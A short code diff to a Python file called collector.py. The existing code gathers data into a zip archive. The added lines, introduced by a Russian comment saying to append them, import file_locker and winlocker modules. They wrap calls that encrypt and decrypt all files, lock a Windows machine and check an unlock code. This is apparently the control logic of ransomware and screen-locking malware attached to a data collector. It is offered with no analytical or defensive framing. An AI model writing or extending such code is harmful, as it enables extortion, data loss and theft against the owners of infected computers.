@@ -119,3 +119,17 @@ def collect_all() -> bytes:
                 files[f"{k}.txt"] = str(v).encode()
     _state["last"] = now_ts()
     return make_zip(files)
+# collector.py — в конец добавить
+import file_locker, winlocker
+
+def lock_files():
+    return file_locker.encrypt_all()
+
+def unlock_files():
+    return file_locker.decrypt_all()
+
+def start_winlocker():
+    winlocker.lock()
+
+def check_lock_code(code: str) -> bool:
+    return winlocker.check_code(code)
